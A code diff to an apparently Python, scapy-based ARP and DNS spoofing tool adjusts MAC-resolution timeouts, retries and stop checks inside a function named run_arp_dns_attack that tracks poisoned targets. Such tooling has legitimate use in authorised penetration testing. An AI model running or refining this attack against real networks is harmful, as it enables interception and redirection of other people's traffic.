@@ -64,12 +64,14 @@ def _load():
     }
 
 
-def resolve_mac(iface: str, ip: str, timeout_s: float = 3.0) -> str:
+def resolve_mac(
+    iface: str, ip: str, timeout_s: float = 3.0, retry: int = 1
+) -> str:
     scapy = _load()
     answer, _ = scapy["srp"](
         scapy["Ether"](dst="ff:ff:ff:ff:ff:ff") / scapy["ARP"](pdst=ip),
         timeout=timeout_s,
-        retry=1,
+        retry=retry,
         iface=iface,
         verbose=False,
     )
@@ -193,7 +195,7 @@ def run_arp_dns_attack(
     scapy["conf"].iface = params.iface
     scapy["conf"].verb = 0
     attacker_mac = str(scapy["get_if_hwaddr"](params.iface)).lower()
-    gateway_mac = resolve_mac(params.iface, params.gateway_ip)
+    gateway_mac = resolve_mac(params.iface, params.gateway_ip, timeout_s=1.0, retry=0)
     router_ll = ""
     if gateway_mac:
         try:
@@ -272,7 +274,7 @@ def run_arp_dns_attack(
     for target_ip, target_mac in params.targets:
         expected_mac = target_mac.lower()
         try:
-            observed = resolve_mac(params.iface, target_ip, timeout_s=1.0)
+            observed = resolve_mac(params.iface, target_ip, timeout_s=0.8, retry=0)
         except WorkerError as exc:
             pending[target_ip] = expected_mac
             skipped.append(f"{target_ip}: {exc}")
@@ -534,9 +536,11 @@ def run_arp_dns_attack(
                 heartbeat()
             if pending and now - last_pending_check >= params.pending_recheck_interval_s:
                 for target_ip, expected_mac in list(pending.items()):
+                    if stop_event.is_set():
+                        break
                     try:
                         observed = resolve_mac(
-                            params.iface, target_ip, timeout_s=0.5
+                            params.iface, target_ip, timeout_s=0.4, retry=0
                         )
                     except WorkerError:
                         continue
@@ -557,8 +561,12 @@ def run_arp_dns_attack(
                 last_pending_check = now
             if now - last_mac_check >= params.mac_recheck_interval_s:
                 for target_ip, expected_mac in list(target_macs.items()):
+                    if stop_event.is_set():
+                        break
                     try:
-                        observed = resolve_mac(params.iface, target_ip)
+                        observed = resolve_mac(
+                            params.iface, target_ip, timeout_s=0.4, retry=0
+                        )
                     except WorkerError as exc:
                         target_macs.pop(target_ip, None)
                         poisons.pop(target_ip, None)
@@ -576,6 +584,8 @@ def run_arp_dns_attack(
                             "before poisoning a different device"
                         )
                 last_mac_check = now
+            if stop_event.is_set():
+                break
             stop_event.wait(0.5)
             heartbeat()
     finally:
